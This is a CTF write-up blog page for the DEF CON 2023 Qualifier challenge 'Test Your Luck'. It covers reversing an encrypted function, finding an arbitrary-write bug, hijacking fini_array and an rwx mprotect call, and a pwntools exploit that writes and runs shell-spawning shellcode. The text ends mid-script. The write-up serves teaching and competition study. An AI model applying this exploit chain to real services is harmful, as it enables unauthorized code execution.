@@ -1,0 +1,344 @@
+<!DOCTYPE html>
+<html lang=en>
+<head>
+    <!-- so meta -->
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="HandheldFriendly" content="True">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5" />
+    <meta name="description" content="https:&#x2F;&#x2F;ctftime.org&#x2F;event&#x2F;1871   Can you beat the hottest new skill-based game sweeping the nation? Is guessing 32 bits really possible within the span of the CTF?   [30 solves]  very fun challenge X">
+<meta property="og:type" content="article">
+<meta property="og:title" content="DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)">
+<meta property="og:url" content="https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/index.html">
+<meta property="og:site_name" content="jir4vv1t">
+<meta property="og:description" content="https:&#x2F;&#x2F;ctftime.org&#x2F;event&#x2F;1871   Can you beat the hottest new skill-based game sweeping the nation? Is guessing 32 bits really possible within the span of the CTF?   [30 solves]  very fun challenge X">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/1.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/2.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/3.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/6.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/4.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/5.png">
+<meta property="article:published_time" content="2023-05-31T22:00:00.000Z">
+<meta property="article:modified_time" content="2026-01-06T19:21:41.613Z">
+<meta property="article:author" content="jir4vv1t">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://jir4vv1t.github.io/images/230601-defcon2023-test-your-luck/1.png">
+    
+    
+      
+        
+          <link rel="shortcut icon" href="/images/judy.jpg">
+        
+      
+      
+        
+          <link rel="icon" type="image/png" href="/images/judy.jpg" sizes="192x192">
+        
+      
+      
+        
+          <link rel="apple-touch-icon" sizes="180x180" href="/images/judy.jpg">
+        
+      
+    
+    <!-- title -->
+    <title>DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)</title>
+    <!-- async scripts -->
+    <!-- Google Analytics -->
+
+
+    <!-- Umami Analytics -->
+
+
+    <!-- styles -->
+    
+<link rel="stylesheet" href="/css/style.css">
+
+    <!-- persian styles -->
+    
+    <!-- rss -->
+    
+    
+	<!-- mathjax -->
+	
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+<body class="max-width mx-auto px3 ltr">
+    
+      <div id="header-post">
+  <a id="menu-icon" href="#" aria-label="Menu"><i class="fa-solid fa-bars fa-lg"></i></a>
+  <a id="menu-icon-tablet" href="#" aria-label="Menu"><i class="fa-solid fa-bars fa-lg"></i></a>
+  <a id="top-icon-tablet" href="#" aria-label="Top" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');" style="display:none;"><i class="fa-solid fa-chevron-up fa-lg"></i></a>
+  <span id="menu">
+    <span id="nav">
+      <ul>
+        <!--
+       --><li><a href="/">Home</a></li><!--
+     --><!--
+       --><li><a href="/archives/">Writing</a></li><!--
+     -->
+      </ul>
+    </span>
+    <br/>
+    <span id="actions">
+      <ul>
+        
+        <li><a class="icon" aria-label="Previous post" href="/2023/06/02/230602-defcon2023-open-house/"><i class="fa-solid fa-chevron-left" aria-hidden="true" onmouseover="$('#i-prev').toggle();" onmouseout="$('#i-prev').toggle();"></i></a></li>
+        
+        
+        <li><a class="icon" aria-label="Next post" href="/2023/04/05/230405-linectf2023-simple_blogger/"><i class="fa-solid fa-chevron-right" aria-hidden="true" onmouseover="$('#i-next').toggle();" onmouseout="$('#i-next').toggle();"></i></a></li>
+        
+        <li><a class="icon" aria-label="Back to top" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa-solid fa-chevron-up" aria-hidden="true" onmouseover="$('#i-top').toggle();" onmouseout="$('#i-top').toggle();"></i></a></li>
+        <li><a class="icon" aria-label="Share post" href="#"><i class="fa-solid fa-share-alt" aria-hidden="true" onmouseover="$('#i-share').toggle();" onmouseout="$('#i-share').toggle();" onclick="$('#share').toggle();return false;"></i></a></li>
+      </ul>
+      <span id="i-prev" class="info" style="display:none;">Previous post</span>
+      <span id="i-next" class="info" style="display:none;">Next post</span>
+      <span id="i-top" class="info" style="display:none;">Back to top</span>
+      <span id="i-share" class="info" style="display:none;">Share post</span>
+    </span>
+    <br/>
+    <div id="share" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/"><i class="fab fa-facebook " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&text=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-twitter " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&title=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-linkedin " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&is_video=false&description=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-pinterest " aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)&body=Check out this article: https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/"><i class="fa-solid fa-envelope " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&title=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-get-pocket " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&title=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-reddit " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&title=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-stumbleupon " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&title=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-digg " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&name=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)&description="><i class="fab fa-tumblr " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://news.ycombinator.com/submitlink?u=https://jir4vv1t.github.io/2023/06/01/230601-defcon2023-test-your-luck/&t=DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)"><i class="fab fa-hacker-news " aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+    
+    
+      <div id="toc">
+        <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Analysis"><span class="toc-number">1.</span> <span class="toc-text">Analysis</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Exploit"><span class="toc-number">2.</span> <span class="toc-text">Exploit</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Exploit-Code"><span class="toc-number">2.1.</span> <span class="toc-text">Exploit Code</span></a></li></ol></li></ol>
+      </div>
+    
+  </span>
+</div>
+
+    
+    <div class="content index py4 ">
+        
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+  <header>
+    
+    <h1 class="posttitle p-name" itemprop="name headline">
+        DEF CON CTF Qualifier 2023 - Test Your Luck (LiveCTF)
+    </h1>
+
+
+
+    <div class="meta">
+      <span class="author p-author h-card" itemprop="author" itemscope itemtype="http://schema.org/Person">
+        <span class="p-name" itemprop="name">jir4vv1t</span>
+      </span>
+      
+    <div class="postdate">
+      
+        <time datetime="2023-05-31T22:00:00.000Z" class="dt-published" itemprop="datePublished">2023-06-01</time>
+        
+      
+    </div>
+
+
+      
+    <div class="article-category">
+        <i class="fa-solid fa-archive"></i>
+        <a class="category-link" href="/categories/WriteUp/">WriteUp</a> › <a class="category-link" href="/categories/WriteUp/Defcon/">Defcon</a>
+    </div>
+
+
+      
+
+    </div>
+  </header>
+  
+
+  <div class="content e-content" itemprop="articleBody">
+    <ul>
+<li><a target="_blank" rel="noopener" href="https://ctftime.org/event/1871">https://ctftime.org/event/1871</a></li>
+</ul>
+<blockquote>
+<p>Can you beat the hottest new skill-based game sweeping the nation? Is guessing 32 bits really possible within the span of the CTF?</p>
+</blockquote>
+<ul>
+<li>[30 solves]</li>
+</ul>
+<p>very fun challenge XD</p>
+<h2 id="Analysis"><a href="#Analysis" class="headerlink" title="Analysis"></a>Analysis</h2><p>It seems to have a bit more logic than the function seen with IDA. So I usually analyzed with GDB. I could find encrypted function in IDA.</p>
+<img src="/images/230601-defcon2023-test-your-luck/1.png" width=550/>
+<br>
+
+<p>The above function was interpreted well during dynamic debugging, so I decided to extract the bytes and patch them.</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br></pre></td><td class="code"><pre><span class="line">gef&gt; x/20i 0x555555556000</span><br><span class="line">   0x555555556000:      endbr64</span><br><span class="line">   0x555555556004:      push   r12</span><br><span class="line">   0x555555556006:      xor    r9d,r9d</span><br><span class="line">   0x555555556009:      xor    r8d,r8d</span><br><span class="line">   0x55555555600c:      mov    ecx,0x8</span><br><span class="line">   0x555555556011:      push   rbp</span><br><span class="line">   0x555555556012:      mov    esi,0x1</span><br><span class="line">   0x555555556017:      mov    edi,0x1</span><br><span class="line">   0x55555555601c:      push   rbx</span><br><span class="line">   0x55555555601d:      sub    rsp,0x20</span><br><span class="line">   0x555555556021:      mov    rax,QWORD PTR fs:0x28</span><br><span class="line">   0x55555555602a:      mov    QWORD PTR [rsp+0x18],rax</span><br><span class="line">   0x55555555602f:      lea    rax,[rip+0xffffffffffffdfca]        # 0x555555554000</span><br><span class="line">   0x555555556036:      lea    rdx,[rsp+0x8]</span><br><span class="line">   0x55555555603b:      lea    rbp,[rsp+0x10]</span><br><span class="line">   0x555555556040:      mov    QWORD PTR [rsp+0x8],rax</span><br><span class="line">   0x555555556045:      call   0x5555555552e9 &lt;syscall&gt;</span><br><span class="line">   0x55555555604a:      lea    r12,[rip+0x22ef]        # 0x555555558340</span><br><span class="line">   0x555555556051:      jmp    0x5555555560a9</span><br><span class="line">   0x555555556053:      nop    DWORD PTR [rax+rax*1+0x0]</span><br><span class="line">...</span><br><span class="line">   0x555555556145:      sub    rax,QWORD PTR fs:0x28</span><br><span class="line">   0x55555555614e:      jne    0x555555556159</span><br><span class="line">   0x555555556150:      add    rsp,0x20</span><br><span class="line">   0x555555556154:      pop    rbx</span><br><span class="line">   0x555555556155:      pop    rbp</span><br><span class="line">   0x555555556156:      pop    r12</span><br><span class="line">   0x555555556158:      ret</span><br><span class="line">   0x555555556159:      call   0x555555555030 &lt;__stack_chk_fail@plt&gt;</span><br><span class="line">   0x55555555615e:      add    BYTE PTR [rax],al</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">gef&gt; p/x 0x55555555615e - 0x555555556000</span><br><span class="line">$3 = 0x15e</span><br><span class="line">gef&gt; print-format --length 0x15e --bitlen 8 --lang py 0x555555556000</span><br><span class="line">buf = [0xf3, 0xf, ... ]</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">buf = [<span class="number">0xf3</span>, <span class="number">0xf</span>, <span class="number">0x1e</span>, <span class="number">0xfa</span>, <span class="number">0x41</span>, <span class="number">0x54</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc0</span>, <span class="number">0xb9</span>, <span class="number">0x8</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x55</span>, <span class="number">0xbe</span>, <span class="number">0x1</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xbf</span>, <span class="number">0x1</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x53</span>, <span class="number">0x48</span>, <span class="number">0x83</span>, <span class="number">0xec</span>, <span class="number">0x20</span>, <span class="number">0x64</span>, <span class="number">0x48</span>, <span class="number">0x8b</span>, <span class="number">0x4</span>, <span class="number">0x25</span>, <span class="number">0x28</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x48</span>, <span class="number">0x89</span>, <span class="number">0x44</span>, <span class="number">0x24</span>, <span class="number">0x18</span>, <span class="number">0x48</span>, <span class="number">0x8d</span>, <span class="number">0x5</span>, <span class="number">0xca</span>, <span class="number">0xdf</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0x48</span>, <span class="number">0x8d</span>, <span class="number">0x54</span>, <span class="number">0x24</span>, <span class="number">0x8</span>, <span class="number">0x48</span>, <span class="number">0x8d</span>, <span class="number">0x6c</span>, <span class="number">0x24</span>, <span class="number">0x10</span>, <span class="number">0x48</span>, <span class="number">0x89</span>, <span class="number">0x44</span>, <span class="number">0x24</span>, <span class="number">0x8</span>, <span class="number">0xe8</span>, <span class="number">0x9f</span>, <span class="number">0xf2</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0x4c</span>, <span class="number">0x8d</span>, <span class="number">0x25</span>, <span class="number">0xef</span>, <span class="number">0x22</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xeb</span>, <span class="number">0x56</span>, <span class="number">0xf</span>, <span class="number">0x1f</span>, <span class="number">0x44</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x48</span>, <span class="number">0x8b</span>, <span class="number">0x5c</span>, <span class="number">0x24</span>, <span class="number">0x10</span>, <span class="number">0x48</span>, <span class="number">0x89</span>, <span class="number">0x5c</span>, <span class="number">0x24</span>, <span class="number">0x8</span>, <span class="number">0x4c</span>, <span class="number">0x39</span>, <span class="number">0xe3</span>, <span class="number">0x72</span>, <span class="number">0xd</span>, <span class="number">0x48</span>, <span class="number">0x3b</span>, <span class="number">0x1d</span>, <span class="number">0x12</span>, <span class="number">0x25</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xf</span>, <span class="number">0x86</span>, <span class="number">0x9c</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x48</span>, <span class="number">0x85</span>, <span class="number">0xdb</span>, <span class="number">0xf</span>, <span class="number">0x84</span>, <span class="number">0xc3</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc0</span>, <span class="number">0x31</span>, <span class="number">0xf6</span>, <span class="number">0x31</span>, <span class="number">0xff</span>, <span class="number">0xb9</span>, <span class="number">0x8</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x48</span>, <span class="number">0x89</span>, <span class="number">0xea</span>, <span class="number">0x48</span>, <span class="number">0xc7</span>, <span class="number">0x44</span>, <span class="number">0x24</span>, <span class="number">0x10</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xe8</span>, <span class="number">0x4c</span>, <span class="number">0xf2</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0x85</span>, <span class="number">0xc0</span>, <span class="number">0x7e</span>, <span class="number">0x4f</span>, <span class="number">0x48</span>, <span class="number">0x8b</span>, <span class="number">0x44</span>, <span class="number">0x24</span>, <span class="number">0x10</span>, <span class="number">0x48</span>, <span class="number">0x89</span>, <span class="number">0x3</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc0</span>, <span class="number">0x31</span>, <span class="number">0xf6</span>, <span class="number">0x31</span>, <span class="number">0xff</span>, <span class="number">0xb9</span>, <span class="number">0x8</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x48</span>, <span class="number">0x89</span>, <span class="number">0xea</span>, <span class="number">0x48</span>, <span class="number">0xc7</span>, <span class="number">0x44</span>, <span class="number">0x24</span>, <span class="number">0x10</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xe8</span>, <span class="number">0x20</span>, <span class="number">0xf2</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0x85</span>, <span class="number">0xc0</span>, <span class="number">0x7f</span>, <span class="number">0x8b</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc0</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x31</span>, <span class="number">0xd2</span>, <span class="number">0xbe</span>, <span class="number">0x1</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xbf</span>, <span class="number">0x3c</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xe8</span>, <span class="number">0x3</span>, <span class="number">0xf2</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0xe9</span>, <span class="number">0x6d</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0xf</span>, <span class="number">0x1f</span>, <span class="number">0x44</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc0</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x31</span>, <span class="number">0xd2</span>, <span class="number">0xbe</span>, <span class="number">0x1</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xbf</span>, <span class="number">0x3c</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xe8</span>, <span class="number">0xe0</span>, <span class="number">0xf1</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0xeb</span>, <span class="number">0x96</span>, <span class="number">0xf</span>, <span class="number">0x1f</span>, <span class="number">0x44</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x45</span>, <span class="number">0x31</span>, <span class="number">0xc0</span>, <span class="number">0x31</span>, <span class="number">0xc9</span>, <span class="number">0x31</span>, <span class="number">0xd2</span>, <span class="number">0xbe</span>, <span class="number">0x4</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xbf</span>, <span class="number">0x3c</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0xe8</span>, <span class="number">0xc0</span>, <span class="number">0xf1</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0x48</span>, <span class="number">0x8b</span>, <span class="number">0x5c</span>, <span class="number">0x24</span>, <span class="number">0x8</span>, <span class="number">0x48</span>, <span class="number">0x85</span>, <span class="number">0xdb</span>, <span class="number">0xf</span>, <span class="number">0x85</span>, <span class="number">0x46</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0xff</span>, <span class="number">0x66</span>, <span class="number">0xf</span>, <span class="number">0x1f</span>, <span class="number">0x84</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x48</span>, <span class="number">0x8b</span>, <span class="number">0x44</span>, <span class="number">0x24</span>, <span class="number">0x18</span>, <span class="number">0x64</span>, <span class="number">0x48</span>, <span class="number">0x2b</span>, <span class="number">0x4</span>, <span class="number">0x25</span>, <span class="number">0x28</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x0</span>, <span class="number">0x75</span>, <span class="number">0x9</span>, <span class="number">0x48</span>, <span class="number">0x83</span>, <span class="number">0xc4</span>, <span class="number">0x20</span>, <span class="number">0x5b</span>, <span class="number">0x5d</span>, <span class="number">0x41</span>, <span class="number">0x5c</span>, <span class="number">0xc3</span>, <span class="number">0xe8</span>, <span class="number">0xd2</span>, <span class="number">0xee</span>, <span class="number">0xff</span>, <span class="number">0xff</span>]</span><br><span class="line"></span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="built_in">len</span>(buf)):</span><br><span class="line">    addr = <span class="number">0x2000</span> + i</span><br><span class="line">    byte = buf[i]</span><br><span class="line"></span><br><span class="line">    cmd = <span class="string">&#x27;patch_byte(&#x27;</span>+<span class="built_in">str</span>(<span class="built_in">hex</span>(addr))+<span class="string">&#x27;,&#x27;</span>+<span class="built_in">str</span>(<span class="built_in">hex</span>(byte))+<span class="string">&#x27;);&#x27;</span></span><br><span class="line">    <span class="built_in">print</span>(cmd) </span><br></pre></td></tr></table></figure>
+
+<p>You can execute the result of executing the above python script as a script in IDA. At this time, the important point is to reflect in IDA, ‘reanalyze program’, and guit IDA. When quiting it, You have to check ‘DON’T SAVE the database’. Now, you can see decompiled source code.</p>
+<br>
+<img src="/images/230601-defcon2023-test-your-luck/2.png" width=550/>
+
+<img src="/images/230601-defcon2023-test-your-luck/3.png" width=550/>
+
+<p>Actually I found arbitrary writes before decoding the function. It is possible to write arbitrarily as many times as desired by using a while statement. The buf is received 8 bytes input by using a syscall. It’s filtering out a specific address including got space. If you want to end the loop, you can send 0. In the 30th line, you can find exactly arbitrary writes.</p>
+<br>
+<img src="/images/230601-defcon2023-test-your-luck/6.png" width=550/>
+
+<p>If you check the sub_2000 function by xref, you can find a function that decodes the sub_2000 function. After decode sub_2000 in that function, call a function that changes the authority of a specific program area to rwx. I named this function mprotect_rwx() function. Since there is no NX bit mitigation for this challenge, I thought it would be nice to use this function.</p>
+<p>The generated_random() function is called after the sub_2000 function is called. The random_value isn’t definitly random. So It could be predictable.</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">dword_45B0 = dword_45B8 + dword_45B0 * dword_45B4;<span class="comment">// random_value 예측 가능</span></span><br><span class="line">random_value = dword_45B0;</span><br></pre></td></tr></table></figure>
+
+<p>Because we have arbitrary writes, you can predict random_value. When this function ends, the main function is finally called, and random_value is used in the main function. If random_value is predicted, ‘Correct!’ is output, otherwise ‘Incorrect’ is output. I couldn’t find any vulnerabilities in the main function.</p>
+<h2 id="Exploit"><a href="#Exploit" class="headerlink" title="Exploit"></a>Exploit</h2><p>At first, the pie address was printed, So I leaked it.</p>
+<p>The strategy is this. Because shellcode execution is possible, I targeted shellcode execution. And I decide to write shellcode at area with w authority by using arbitrary writes. It was difficult to know stack address, So I wanted to make the most of the pie address I currently know.</p>
+<img src="/images/230601-defcon2023-test-your-luck/4.png" width=600/>
+
+<p>When mprotect_rwx() function was called, the above area was changed to rwx autority. So I thought this area was suitable for writing shellcode. For this, I decided to have the mprotect_rwx() function call instead of the generate_random() function. Finally sub_2000 function is called one more time by using fini_array.</p>
+<p>The sub_2000 is called one more, and now arbitrary writes are possible to the program area given the rwx permission. In the sub_2000 function, it was determined that the area below, which ends after arbitrary writing is finished, is the most suitable for writing shellcode.</p>
+<img src="/images/230601-defcon2023-test-your-luck/5.png" width=550/>
+<br>
+
+<h3 id="Exploit-Code"><a href="#Exploit-Code" class="headerlink" title="Exploit Code"></a>Exploit Code</h3><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.arch = <span class="string">&#x27;amd64&#x27;</span></span><br><span class="line"><span class="comment"># context.log_level = &#x27;DEBUG&#x27;</span></span><br><span class="line"></span><br><span class="line">HOST = os.environ.get(<span class="string">&#x27;HOST&#x27;</span>, <span class="string">&#x27;localhost&#x27;</span>)</span><br><span class="line">PORT = <span class="number">31337</span></span><br><span class="line"></span><br><span class="line">p = remote(HOST, <span class="built_in">int</span>(PORT))</span><br><span class="line"><span class="comment"># p = process(&#x27;./../handout/challenge&#x27;)</span></span><br><span class="line"></span><br><span class="line">pie_base = u64(p.recv(<span class="number">6</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line"><span class="comment"># info(hex(pie_base))</span></span><br><span class="line"></span><br><span class="line">fini_array = pie_base + <span class="number">0x4338</span></span><br><span class="line"></span><br><span class="line">p.send(p64(pie_base + <span class="number">0x4330</span>)) <span class="comment"># generate_random</span></span><br><span class="line">p.send(p64(pie_base + <span class="number">0x1370</span>)) <span class="comment"># mprotect_rwx</span></span><br><span class="line"></span><br><span class="line">p.send(p64(fini_array)) </span><br><span class="line">p.send(p64(pie_base + <span class="number">0x2000</span>)) <span class="comment"># one more</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># exit sub_2000</span></span><br><span class="line">p.send(p8(<span class="number">0</span>)) </span><br><span class="line"></span><br><span class="line"><span class="comment"># for main</span></span><br><span class="line">p.send(p8(<span class="number">0</span>)) </span><br><span class="line"></span><br><span class="line"><span class="string">&#x27;&#x27;&#x27; one more sub_2000 &#x27;&#x27;&#x27;</span></span><br><span class="line">shellcode_addr = pie_base + <span class="number">0x2140</span> </span><br><span class="line"></span><br><span class="line">shellcode = asm(shellcraft.sh())</span><br><span class="line"><span class="comment"># print(hex(len(shellcode))) # 0x30</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">6</span>):</span><br><span class="line">    p.send(p64(shellcode_addr + i*<span class="number">8</span>))</span><br><span class="line">    p.send(shellcode[i*<span class="number">8</span>:i*<span class="number">8</span>+<span class="number">8</span>])</span><br><span class="line"></span><br><span class="line"><span class="comment"># exit sub_2000</span></span><br><span class="line">p.send(p8(<span class="number">0</span>)) </span><br><span class="line"></span><br><span class="line">p.sendline(<span class="string">b&#x27;./submitter&#x27;</span>)</span><br><span class="line"><span class="comment"># flag = p.recvline_contains(b&#x27;LiveCTF&#123;&#x27;).decode().strip()</span></span><br><span class="line"><span class="comment"># log.info(&#x27;Flag: 